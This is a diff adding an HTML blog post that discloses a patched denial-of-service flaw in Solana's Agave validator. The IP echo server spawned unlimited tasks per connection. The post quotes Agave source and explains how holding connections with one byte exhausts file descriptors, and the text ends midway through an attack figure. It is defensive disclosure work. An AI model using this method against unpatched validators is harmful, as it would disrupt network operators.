@@ -1,0 +1,465 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>$100,000 in bug bounty from one missing limit in Solana's validator | Shinigami</title>
+<link rel="icon" href="../../favicon.ico">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="description" content="Agave's IP echo server accepted every TCP connection and spawned a task for each, with no limit. Any host that could reach a validator's gossip port could make it hold sockets, tasks and file descriptors without bound. Discovered by Shinigami after repeated scans with Codex and GPT-5.4 had missed it.">
+<link rel="preload" href="/fonts/jacquard24.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="/fonts/jetbrains-mono.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="/fonts/source-serif-4.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../research.css">
+<script src="../transitions.js" defer></script>
+</head>
+<body data-base="../">
+<main>
+<article class="article grid">
+  <h1 class="article-title">$100,000 in bug bounty from one missing limit in Solana's validator</h1>
+
+  <aside class="article-meta mono">
+    <p><time datetime="2026-12-17">2026-12-17</time></p>
+    <p class="read-time"></p>
+  </aside>
+
+  <div class="article-body">
+    <p>Every <a href="https://github.com/anza-xyz/agave">Agave</a> validator runs a small TCP service called the IP echo server. Until March 2026, it accepted every connection it was offered and spawned a task for each one, with no limit on how many could be open at once. Any host that could reach a validator's gossip port could make the validator process hold a task, a socket and a file descriptor per connection, as many as it cared to open.</p>
+    <p>Anza fixed it in <a href="https://github.com/anza-xyz/agave/pull/11417">#11417</a> and shipped the fix in <a href="https://github.com/anza-xyz/agave/releases/tag/v3.1.11">v3.1.11</a> and <a href="https://github.com/anza-xyz/agave/releases/tag/v4.0.0-beta.3">v4.0.0-beta.3</a> on March 20, 2026. The report was awarded a $100,000 bug bounty (the value of the SOL in dollar terms at the time the bounty was received).</p>
+    <p>Shinigami discovered this vulnerability. Before Shinigami ran on Agave, we had scanned the same code several times with Codex and GPT-5.4. None of those runs reported it.</p>
+    <p>Shinigami is a purpose-built, high-performance harness for finding vulnerabilities. It does not hand a repository to one model and wait. It runs a self-coordinated swarm: agents are created as the work requires them, split the code between them, write their own prompts for the next step, and pass leads to one another to confirm or discard. It applies state-of-the-art techniques to reach frontier-level performance using open-weight models.</p>
+
+    <h2>Background</h2>
+    <p><a href="https://solana.com">Solana</a> validators find each other over gossip. <a href="https://github.com/anza-xyz/agave">Agave</a>, maintained by <a href="https://www.anza.xyz">Anza</a>, is the validator client that most of the network runs, directly or through forks such as <a href="https://github.com/jito-foundation/jito-solana">Jito-Solana</a>.</p>
+    <p>A node joining a cluster needs three things it cannot work out alone: its public IP address, whether its ports are reachable from outside, and the cluster's shred version.<span class="note">The shred version is derived from the genesis hash and hard forks. Nodes with a different shred version reject each other's shreds and gossip, so a node has to know the cluster's value before it can take part.</span> It gets all three from an entrypoint, by asking that node's IP echo server.</p>
+    <figure class="figure fig-anim">
+      <svg class="fig-d" viewBox="0 0 760 354" role="img" aria-labelledby="f1t" font-family="'JetBrains Mono', ui-monospace, monospace">
+      <title id="f1t">The IP echo exchange between a joining node and an entrypoint</title>
+      <rect x="0" y="0" width="760" height="354" fill="#f2f1ed"/>
+      <g class="s" style="--d:0s"><text x="130" y="40" font-size="14" fill="#141414" text-anchor="middle">new node</text><text x="130" y="58" font-size="11" fill="#141414" fill-opacity=".5" text-anchor="middle">joining</text></g>
+      <g class="s" style="--d:0s"><text x="630" y="40" font-size="14" fill="#141414" text-anchor="middle">entrypoint</text><text x="630" y="58" font-size="11" fill="#141414" fill-opacity=".5" text-anchor="middle">gossip port, tcp</text></g>
+      <line class="draw" pathLength="1" x1="130" y1="74" x2="130" y2="338" stroke="#141414" stroke-opacity=".25" style="--d:.1s"/>
+      <line class="draw" pathLength="1" x1="630" y1="74" x2="630" y2="338" stroke="#141414" stroke-opacity=".25" style="--d:.1s"/>
+      <line class="draw" pathLength="1" x1="136" y1="104" x2="622" y2="104" stroke="#141414" stroke-width="1" style="--d:0.45s"/>
+      <path class="s" d="M624 104 L617 100 L617 108z" fill="#141414" style="--d:0.75s"/>
+      <g class="s" style="--d:0.45s"><text x="380.0" y="95" font-size="13" fill="#141414" text-anchor="middle">connect</text></g>
+      <line class="draw" pathLength="1" x1="136" y1="150" x2="622" y2="150" stroke="#141414" stroke-width="1" style="--d:0.95s"/>
+      <path class="s" d="M624 150 L617 146 L617 154z" fill="#141414" style="--d:1.25s"/>
+      <g class="s" style="--d:0.95s"><text x="380.0" y="141" font-size="13" fill="#141414" text-anchor="middle">request, 21 bytes</text><text x="380.0" y="167" font-size="11" fill="#141414" fill-opacity=".62" text-anchor="middle">\0\0\0\0 · 4 tcp · 4 udp ports</text></g>
+      <line class="s" x1="624" y1="210" x2="138" y2="210" stroke="#141414" stroke-width="1" stroke-dasharray="4 4" style="--d:1.45s"/>
+      <path class="s" d="M136 210 L143 206 L143 214z" fill="#141414" style="--d:1.75s"/>
+      <g class="s" style="--d:1.45s"><text x="380.0" y="201" font-size="13" fill="#141414" text-anchor="middle">udp datagram to each port</text></g>
+      <line class="draw" pathLength="1" x1="624" y1="256" x2="138" y2="256" stroke="#141414" stroke-width="1" style="--d:1.95s"/>
+      <path class="s" d="M136 256 L143 252 L143 260z" fill="#141414" style="--d:2.25s"/>
+      <g class="s" style="--d:1.95s"><text x="380.0" y="247" font-size="13" fill="#141414" text-anchor="middle">tcp connect to each port</text></g>
+      <line class="draw" pathLength="1" x1="624" y1="302" x2="138" y2="302" stroke="#c1121f" stroke-width="1.5" style="--d:2.45s"/>
+      <path class="s" d="M136 302 L143 298 L143 306z" fill="#c1121f" style="--d:2.75s"/>
+      <g class="s" style="--d:2.45s"><text x="380.0" y="293" font-size="13" fill="#c1121f" text-anchor="middle">your ip + shred version</text></g>
+      </svg>
+      <svg class="fig-m" viewBox="0 0 360 374" role="img" aria-labelledby="f1mt" font-family="'JetBrains Mono', ui-monospace, monospace">
+      <title id="f1mt">The IP echo exchange between a joining node and an entrypoint</title>
+      <rect x="0" y="0" width="360" height="374" fill="#f2f1ed"/>
+      <g class="s" style="--d:0s"><text x="60" y="40" font-size="13" fill="#141414" text-anchor="middle">new node</text><text x="60" y="58" font-size="11" fill="#141414" fill-opacity=".5" text-anchor="middle">joining</text></g>
+      <g class="s" style="--d:0s"><text x="300" y="40" font-size="13" fill="#141414" text-anchor="middle">entrypoint</text><text x="300" y="58" font-size="11" fill="#141414" fill-opacity=".5" text-anchor="middle">gossip port, tcp</text></g>
+      <line class="draw" pathLength="1" x1="60" y1="74" x2="60" y2="358" stroke="#141414" stroke-opacity=".25" style="--d:.1s"/>
+      <line class="draw" pathLength="1" x1="300" y1="74" x2="300" y2="358" stroke="#141414" stroke-opacity=".25" style="--d:.1s"/>
+      <line class="draw" pathLength="1" x1="66" y1="104" x2="292" y2="104" stroke="#141414" stroke-width="1" style="--d:0.45s"/>
+      <path class="s" d="M294 104 L287 100 L287 108z" fill="#141414" style="--d:0.75s"/>
+      <g class="s" style="--d:0.45s"><text x="180.0" y="95" font-size="12" fill="#141414" text-anchor="middle">connect</text></g>
+      <line class="draw" pathLength="1" x1="66" y1="154" x2="292" y2="154" stroke="#141414" stroke-width="1" style="--d:0.95s"/>
+      <path class="s" d="M294 154 L287 150 L287 158z" fill="#141414" style="--d:1.25s"/>
+      <g class="s" style="--d:0.95s"><text x="180.0" y="145" font-size="12" fill="#141414" text-anchor="middle">request, 21 bytes</text><text x="180.0" y="171" font-size="11" fill="#141414" fill-opacity=".62" text-anchor="middle">\0\0\0\0 · 4 tcp · 4 udp ports</text></g>
+      <line class="s" x1="294" y1="218" x2="68" y2="218" stroke="#141414" stroke-width="1" stroke-dasharray="4 4" style="--d:1.45s"/>
+      <path class="s" d="M66 218 L73 214 L73 222z" fill="#141414" style="--d:1.75s"/>
+      <g class="s" style="--d:1.45s"><text x="180.0" y="209" font-size="12" fill="#141414" text-anchor="middle">udp datagram to each port</text></g>
+      <line class="draw" pathLength="1" x1="294" y1="268" x2="68" y2="268" stroke="#141414" stroke-width="1" style="--d:1.95s"/>
+      <path class="s" d="M66 268 L73 264 L73 272z" fill="#141414" style="--d:2.25s"/>
+      <g class="s" style="--d:1.95s"><text x="180.0" y="259" font-size="12" fill="#141414" text-anchor="middle">tcp connect to each port</text></g>
+      <line class="draw" pathLength="1" x1="294" y1="318" x2="68" y2="318" stroke="#c1121f" stroke-width="1.5" style="--d:2.45s"/>
+      <path class="s" d="M66 318 L73 314 L73 322z" fill="#c1121f" style="--d:2.75s"/>
+      <g class="s" style="--d:2.45s"><text x="180.0" y="309" font-size="12" fill="#c1121f" text-anchor="middle">your ip + shred version</text></g>
+      </svg>
+      <figcaption>Figure 1: One exchange. The entrypoint probes the ports the node named, then tells it the address it connected from.</figcaption>
+    </figure>
+    <p>The request is a fixed 21 bytes: a four-byte zero header, four TCP ports, four UDP ports and a trailing newline. The server sends a datagram to each UDP port, opens a TCP connection to each TCP port, and replies with the address it saw and its shred version.<span class="note">The client uses the probes in <a href="https://github.com/anza-xyz/agave/blob/ce2b875e7a9587106cb505e14ab769f9356b8238/net-utils/src/ip_echo_client.rs#L127"><code>verify_all_reachable_tcp</code></a> and <a href="https://github.com/anza-xyz/agave/blob/ce2b875e7a9587106cb505e14ab769f9356b8238/net-utils/src/ip_echo_client.rs#L238"><code>verify_all_reachable_udp</code></a> to check that its own ports are open before it starts.</span></p>
+<pre data-title="ip_echo_server.rs" data-href="https://github.com/anza-xyz/agave/blob/ce2b875e7a9587106cb505e14ab769f9356b8238/net-utils/src/ip_echo_server.rs#L20-L35"><code class="language-rust">
+pub type IpEchoServer = Runtime;
+
+// IP echo requests require little computation and come in fairly infrequently,
+// so default to two server workers to avoid overhead:
+// - One thread to monitor the TcpListener and spawn async tasks
+// - One thread to service the spawned tasks
+pub const DEFAULT_IP_ECHO_SERVER_THREADS: NonZeroUsize = NonZeroUsize::new(2).unwrap();
+pub const MAX_PORT_COUNT_PER_MESSAGE: usize = 4;
+
+const IO_TIMEOUT: Duration = Duration::from_secs(5);
+
+#[derive(Serialize, Deserialize, Default, Debug)]
+pub(crate) struct IpEchoServerMessage {
+    tcp_ports: [u16; MAX_PORT_COUNT_PER_MESSAGE], // Fixed size list of ports to avoid vec serde
+    udp_ports: [u16; MAX_PORT_COUNT_PER_MESSAGE], // Fixed size list of ports to avoid vec serde
+}
+</code></pre>
+    <p>The server is not optional and not only on entrypoints. Every validator binds it to the TCP side of its gossip port<span class="note">In <a href="https://github.com/anza-xyz/agave/blob/ce2b875e7a9587106cb505e14ab769f9356b8238/gossip/src/node.rs#L150-L160"><code>gossip/src/node.rs</code></a>, <code>bind_gossip_port_in_range</code> returns the UDP gossip socket and a TCP listener on the same port. The listener becomes <code>ip_echo</code>.</span> and starts it in <code>Validator::new_with_exit</code>:</p>
+<pre data-title="validator.rs" data-href="https://github.com/anza-xyz/agave/blob/ce2b875e7a9587106cb505e14ab769f9356b8238/core/src/validator.rs#L1407-L1414"><code class="language-rust">
+let ip_echo_server = match node.sockets.ip_echo {
+    None =&gt; None,
+    Some(tcp_listener) =&gt; Some(solana_net_utils::ip_echo_server(
+        tcp_listener,
+        config.ip_echo_server_threads,
+        Some(node.info.shred_version()),
+    )),
+};
+</code></pre>
+    <p>The gossip port is public by design: other nodes must reach it for the cluster to work. The IP echo server is therefore reachable by anyone on the internet, and it runs inside the validator process.</p>
+
+    <h2>Root cause</h2>
+    <p>The server is an accept loop. Each accepted socket is moved into a new task on the server's runtime:</p>
+<pre data-title="ip_echo_server.rs, accept loop" data-href="https://github.com/anza-xyz/agave/blob/ce2b875e7a9587106cb505e14ab769f9356b8238/net-utils/src/ip_echo_server.rs#L153-L171"><code class="language-rust">
+async fn run_echo_server(tcp_listener: std::net::TcpListener, shred_version: Option&lt;u16&gt;) {
+    info!("bound to {:?}", tcp_listener.local_addr().unwrap());
+    let tcp_listener =
+        TcpListener::from_std(tcp_listener).expect("Failed to convert std::TcpListener");
+
+    loop {
+        let connection = tcp_listener.accept().await;
+        match connection {
+            Ok((socket, peer_addr)) =&gt; {
+                runtime::Handle::current().spawn(async move {
+                    if let Err(err) = process_connection(socket, peer_addr, shred_version).await {
+                        info!("session failed: {err:?}");
+                    }
+                });
+            }
+            Err(err) =&gt; warn!("listener accept failed: {err:?}"),
+        }
+    }
+}
+</code></pre>
+    <p>There is no semaphore, no count of open sessions, no per-address limit and no check before <code>spawn</code>. The loop admits connections as fast as the kernel completes handshakes.</p>
+    <p>The first thing each task does is wait for the full 21-byte request, for up to five seconds:</p>
+<pre data-title="ip_echo_server.rs, process_connection" data-href="https://github.com/anza-xyz/agave/blob/ce2b875e7a9587106cb505e14ab769f9356b8238/net-utils/src/ip_echo_server.rs#L64-L77"><code class="language-rust">
+async fn process_connection(
+    mut socket: TcpStream,
+    peer_addr: SocketAddr,
+    shred_version: Option&lt;u16&gt;,
+) -&gt; io::Result&lt;()&gt; {
+    info!("connection from {peer_addr:?}");
+
+    let mut data = vec![0u8; ip_echo_server_request_length()];
+
+    let mut writer = {
+        let (mut reader, writer) = socket.split();
+        let _ = timeout(IO_TIMEOUT, reader.read_exact(&amp;mut data)).await??;
+        writer
+    };
+</code></pre>
+    <p>A client that connects and sends one byte keeps the task parked in <code>read_exact</code> until <code>IO_TIMEOUT</code> expires. A parked task uses no thread time, so two worker threads can carry any number of them. Each one still holds its socket, its file descriptor and its memory. The runtime limits how much work runs at once. Nothing limits how much is held.<span class="note">A well-formed request could hold a task longer. Each step had its own five-second timeout: the read, then a TCP connection to each of up to four ports the client named. A client that accepted each of those connections just before its timeout held the task for nearly 25 seconds. The final write had no timeout at all.</span></p>
+    <p>The number of open sessions is the connection rate multiplied by the hold time. With the hold fixed at five seconds by the server, the attacker sets the rate, and nothing in the server pushes back.</p>
+
+    <h2>Attack</h2>
+    <figure class="figure fig-anim">
+      <svg class="fig-d" viewBox="0 0 760 350" role="img" aria-labelledby="f2t" font-family="'JetBrains Mono', ui-monospace, monospace">
+      <title id="f2t">One attacker holding 120 connections, each a task, socket and file descriptor</title>
+      <rect x="0" y="0" width="760" height="350" fill="#f2f1ed"/>
+      <g class="s" style="--d:0.00s"><rect x="40" y="40" width="190" height="96" fill="#f2f1ed" stroke="#141414"/><text x="56" y="62" font-size="11" fill="#141414" fill-opacity=".5">01</text><text x="56" y="90" font-size="14" fill="#141414">attacker</text><text x="56" y="114" font-size="12" fill="#141414" fill-opacity=".62">sends 1 byte, waits</text></g>
+      <g class="s" style="--d:0.50s"><rect x="40" y="190" width="190" height="96" fill="#f2f1ed" stroke="#141414"/><text x="56" y="212" font-size="11" fill="#141414" fill-opacity=".5">02</text><text x="56" y="240" font-size="14" fill="#141414">accept loop</text><text x="56" y="264" font-size="12" fill="#141414" fill-opacity=".62">spawn per socket</text></g>
+      <line class="draw" pathLength="1" x1="135" y1="138" x2="135" y2="186" stroke="#141414" style="--d:0.30s"/>
+      <path class="s" d="M135 188 L131 181 L139 181z" fill="#141414" style="--d:0.60s"/>
+      <g class="s" style="--d:.9s"><line class="flow" x1="232" y1="238" x2="300" y2="238" stroke="#141414"/><path d="M304 238 L297 234 L297 242z" fill="#141414"/></g>
+      <g class="s" style="--d:.9s"><text x="320" y="112" font-size="13" fill="#141414">tasks held in read_exact</text><text x="320" y="132" font-size="12" fill="#141414" fill-opacity=".62">one socket + fd each, up to 5 s</text></g>
+      <rect class="s" x="320" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.10s"/><rect class="s" x="340" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.12s"/><rect class="s" x="360" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.14s"/><rect class="s" x="380" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.17s"/><rect class="s" x="400" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.19s"/><rect class="s" x="420" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.21s"/><rect class="s" x="440" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.23s"/><rect class="s" x="460" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.25s"/><rect class="s" x="480" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.27s"/><rect class="s" x="500" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.30s"/><rect class="s" x="520" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.32s"/><rect class="s" x="540" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.34s"/><rect class="s" x="560" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.36s"/><rect class="s" x="580" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.38s"/><rect class="s" x="600" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.40s"/><rect class="s" x="620" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.43s"/><rect class="s" x="640" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.45s"/><rect class="s" x="660" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.47s"/><rect class="s" x="680" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.49s"/><rect class="s" x="700" y="150" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.51s"/>
+      <rect class="s" x="320" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.53s"/><rect class="s" x="340" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.56s"/><rect class="s" x="360" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.58s"/><rect class="s" x="380" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.60s"/><rect class="s" x="400" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.62s"/><rect class="s" x="420" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.64s"/><rect class="s" x="440" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.66s"/><rect class="s" x="460" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.69s"/><rect class="s" x="480" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.71s"/><rect class="s" x="500" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.73s"/><rect class="s" x="520" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.75s"/><rect class="s" x="540" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.77s"/><rect class="s" x="560" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.79s"/><rect class="s" x="580" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.81s"/><rect class="s" x="600" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.84s"/><rect class="s" x="620" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.86s"/><rect class="s" x="640" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.88s"/><rect class="s" x="660" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.90s"/><rect class="s" x="680" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.92s"/><rect class="s" x="700" y="170" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.95s"/>
+      <rect class="s" x="320" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.97s"/><rect class="s" x="340" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:1.99s"/><rect class="s" x="360" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.01s"/><rect class="s" x="380" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.03s"/><rect class="s" x="400" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.05s"/><rect class="s" x="420" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.08s"/><rect class="s" x="440" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.10s"/><rect class="s" x="460" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.12s"/><rect class="s" x="480" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.14s"/><rect class="s" x="500" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.16s"/><rect class="s" x="520" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.18s"/><rect class="s" x="540" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.21s"/><rect class="s" x="560" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.23s"/><rect class="s" x="580" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.25s"/><rect class="s" x="600" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.27s"/><rect class="s" x="620" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.29s"/><rect class="s" x="640" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.31s"/><rect class="s" x="660" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.33s"/><rect class="s" x="680" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.36s"/><rect class="s" x="700" y="190" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.38s"/>
+      <rect class="s" x="320" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.40s"/><rect class="s" x="340" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.42s"/><rect class="s" x="360" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.44s"/><rect class="s" x="380" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.46s"/><rect class="s" x="400" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.49s"/><rect class="s" x="420" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.51s"/><rect class="s" x="440" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.53s"/><rect class="s" x="460" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.55s"/><rect class="s" x="480" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.57s"/><rect class="s" x="500" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.60s"/><rect class="s" x="520" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.62s"/><rect class="s" x="540" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.64s"/><rect class="s" x="560" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.66s"/><rect class="s" x="580" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.68s"/><rect class="s" x="600" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.70s"/><rect class="s" x="620" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.73s"/><rect class="s" x="640" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.75s"/><rect class="s" x="660" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.77s"/><rect class="s" x="680" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.79s"/><rect class="s" x="700" y="210" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.81s"/>
+      <rect class="s" x="320" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.83s"/><rect class="s" x="340" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.85s"/><rect class="s" x="360" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.88s"/><rect class="s" x="380" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.90s"/><rect class="s" x="400" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.92s"/><rect class="s" x="420" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.94s"/><rect class="s" x="440" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.96s"/><rect class="s" x="460" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:2.99s"/><rect class="s" x="480" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.01s"/><rect class="s" x="500" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.03s"/><rect class="s" x="520" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.05s"/><rect class="s" x="540" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.07s"/><rect class="s" x="560" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.09s"/><rect class="s" x="580" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.12s"/><rect class="s" x="600" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.14s"/><rect class="s" x="620" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.16s"/><rect class="s" x="640" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.18s"/><rect class="s" x="660" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.20s"/><rect class="s" x="680" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.22s"/><rect class="s" x="700" y="230" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.25s"/>
+      <rect class="s" x="320" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.27s"/><rect class="s" x="340" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.29s"/><rect class="s" x="360" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.31s"/><rect class="s" x="380" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.33s"/><rect class="s" x="400" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.35s"/><rect class="s" x="420" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.38s"/><rect class="s" x="440" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.40s"/><rect class="s" x="460" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.42s"/><rect class="s" x="480" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.44s"/><rect class="s" x="500" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.46s"/><rect class="s" x="520" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.48s"/><rect class="s" x="540" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.51s"/><rect class="s" x="560" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.53s"/><rect class="s" x="580" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.55s"/><rect class="s" x="600" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.57s"/><rect class="s" x="620" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.59s"/><rect class="s" x="640" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.61s"/><rect class="s" x="660" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.63s"/><rect class="s" x="680" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.66s"/><rect class="s" x="700" y="250" width="15" height="15" fill="#141414" fill-opacity=".85" style="--d:3.68s"/>
+      <g class="s" style="--d:3.9s"><text x="320" y="300" font-size="14" fill="#c1121f">fds  10 → 130</text></g>
+      <g class="s" style="--d:3.9s"><text x="320" y="322" font-size="12" fill="#141414" fill-opacity=".62">runtime: 2 worker threads, no cap on tasks</text></g>
+      </svg>
+      <svg class="fig-m" viewBox="0 0 360 562" role="img" aria-labelledby="f2mt" font-family="'JetBrains Mono', ui-monospace, monospace">
+      <title id="f2mt">One attacker holding 120 connections, each a task, socket and file descriptor</title>
+      <rect x="0" y="0" width="360" height="562" fill="#f2f1ed"/>
+      <g class="s" style="--d:0.00s"><rect x="40" y="20" width="280" height="64" fill="#f2f1ed" stroke="#141414"/><text x="56" y="50" font-size="15" fill="#141414">attacker</text><text x="56" y="72" font-size="12" fill="#141414" fill-opacity=".62">sends 1 byte, waits</text></g>
+      <line class="draw" pathLength="1" x1="180" y1="86" x2="180" y2="106" stroke="#141414" style="--d:0.30s"/>
+      <path class="s" d="M180 108 L176 101 L184 101z" fill="#141414" style="--d:0.60s"/>
+      <g class="s" style="--d:0.50s"><rect x="40" y="110" width="280" height="64" fill="#f2f1ed" stroke="#141414"/><text x="56" y="140" font-size="15" fill="#141414">accept loop</text><text x="56" y="162" font-size="12" fill="#141414" fill-opacity=".62">spawn per socket</text></g>
+      <g class="s" style="--d:.9s"><line class="flow" x1="180" y1="176" x2="180" y2="198" stroke="#141414"/><path d="M180 202 L176 195 L184 195z" fill="#141414"/></g>
+      <g class="s" style="--d:.9s"><text x="40" y="226" font-size="13" fill="#141414">tasks held in read_exact</text><text x="40" y="246" font-size="12" fill="#141414" fill-opacity=".62">one socket + fd each, up to 5 s</text></g>
